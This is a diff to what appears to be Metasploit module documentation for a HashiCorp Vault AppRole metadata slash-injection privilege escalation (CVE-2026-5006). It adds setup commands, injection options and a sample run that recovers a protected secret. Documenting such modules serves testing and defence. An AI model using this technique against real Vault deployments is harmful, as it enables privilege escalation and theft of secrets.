@@ -30,6 +30,7 @@ policy and role:
 
 ```
 # with a root token exported as VAULT_TOKEN
+vault auth enable approle
 ACC=$(vault auth list -format=json | jq -r '."approle/".accessor')
 
 vault policy write edge-scoped - <<POL
@@ -72,15 +73,21 @@ AppRole `role_id` of the leaked credential. Required.
 ### SECRET_ID
 AppRole `secret_id` of the leaked credential. Required.
 
+### APPROLE_MOUNT
+Name of the AppRole auth mount, without the `auth/` prefix. Default `approle`.
+
 ### APPROLE_NAME
 Name of the AppRole the leaked credential is allowed to self-rotate. This must match the
-role referenced by the `auth/approle/role/<name>/secret-id` create/update grant. Default
+role referenced by the `auth/<mount>/role/<name>/secret-id` create/update grant. Default
 `edge-nifi`.
 
+### METADATA_KEY
+Secret-id metadata key used by the templated policy. Default `scope`.
+
 ### INJECT_SCOPE
-The value placed into the newly minted secret-id's `metadata.scope`. Because it is
-interpolated into the templated policy path, slashes traverse across path segments.
-Default `platform/nomad/bootstrap`.
+The value placed into the selected secret-id metadata key. Because it is interpolated
+into the templated policy path, slashes traverse across path segments. Default
+`platform/nomad/bootstrap`.
 
 ### SECRET_PATH
 KV v2 data path to read after escalation. For a KV v2 mount at `secret/`, a secret stored
@@ -105,8 +112,8 @@ msf6 auxiliary(gather/vault_approle_metadata_slash_injection) > run
 [*] Running automatic check ("set AutoCheck false" to disable)
 [+] The target appears to be vulnerable. HashiCorp Vault 2.0.3 is affected by CVE-2026-5006
 [+] Authenticated with the leaked AppRole credential (token hvs.CAESIHcd...)
-[*] Baseline read of secret/data/platform/nomad/bootstrap/token denied (HTTP 403), attempting slash injection
 [+] Minted secret-id with injected metadata.scope=platform/nomad/bootstrap (347892fa-6fe...)
+[*] Baseline read of secret/data/platform/nomad/bootstrap/token denied (HTTP 403), attempting slash injection
 [+] Acquired escalated token (hvs.CAESIIR4...)
 [+] Recovered secret at secret/data/platform/nomad/bootstrap/token:
     value = 6322b903-fe5d-44ad-ab60-710e0845a8da
